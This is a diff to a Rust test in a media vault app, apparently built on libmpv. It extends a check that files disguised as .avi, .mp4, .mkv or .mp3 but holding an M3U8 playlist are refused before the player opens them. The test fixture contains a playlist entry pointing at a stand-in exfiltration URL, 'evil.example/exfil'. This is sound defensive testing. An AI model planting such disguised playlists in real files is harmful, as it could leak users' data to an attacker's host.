@@ -942,25 +942,29 @@ mod tests {
     }
 
     #[test]
-    fn spoofed_avi_is_refused_with_invalid_avi_problem() {
-        let (_cfg, _vault, src, app) = unlocked_test_app(4096, 16);
+    fn a_playlist_with_a_media_name_is_refused() {
+        let (_cfg, _vault, src, app) = unlocked_test_app(4096, 32);
 
-        // A fake `.avi` carrying an M3U8 playlist / HTML payload must be rejected
-        // before libmpv receives any bytes.
+        // libmpv would open what the playlist names, so it gets nothing of it.
         let fake = b"#EXTM3U\n#EXTINF:10,\nhttps://evil.example/exfil\n".repeat(4);
-        let entry_id = import_file(&app, src.path(), "spoofed.avi", &fake);
-        let uri = CString::new(format!("pyxis://{entry_id}")).unwrap();
-        let mut info = empty_info();
-        let reg_ptr = app.mpv_registry_id() as usize as *mut c_void;
+        for (name, problem) in [
+            ("spoofed.avi", "invalid-avi"),
+            ("spoofed.mp4", "not-media"),
+            ("spoofed.mkv", "not-media"),
+            ("spoofed.mp3", "not-media"),
+        ] {
+            let entry_id = import_file(&app, src.path(), name, &fake);
+            let uri = CString::new(format!("pyxis://{entry_id}")).unwrap();
+            let mut info = empty_info();
+            let reg_ptr = app.mpv_registry_id() as usize as *mut c_void;
 
-        // SAFETY: Valid pointers for open callback test.
-        let rc = unsafe { pyxis_open_fn(reg_ptr, uri.as_ptr() as *mut c_char, &mut info) };
-        assert_eq!(rc, MPV_ERROR_LOADING_FAILED);
-        assert!(info.cookie.is_null());
-        assert_eq!(
-            app.video_problem(entry_id).unwrap().as_deref(),
-            Some("invalid-avi")
-        );
+            // SAFETY: Valid pointers for open callback test.
+            let rc = unsafe { pyxis_open_fn(reg_ptr, uri.as_ptr() as *mut c_char, &mut info) };
+            assert_eq!(rc, MPV_ERROR_LOADING_FAILED, "{name}");
+            assert!(info.cookie.is_null(), "{name}");
+            let noted = app.video_problem(entry_id).unwrap();
+            assert_eq!(noted.as_deref(), Some(problem), "{name}");
+        }
 
         app.shutdown();
     }
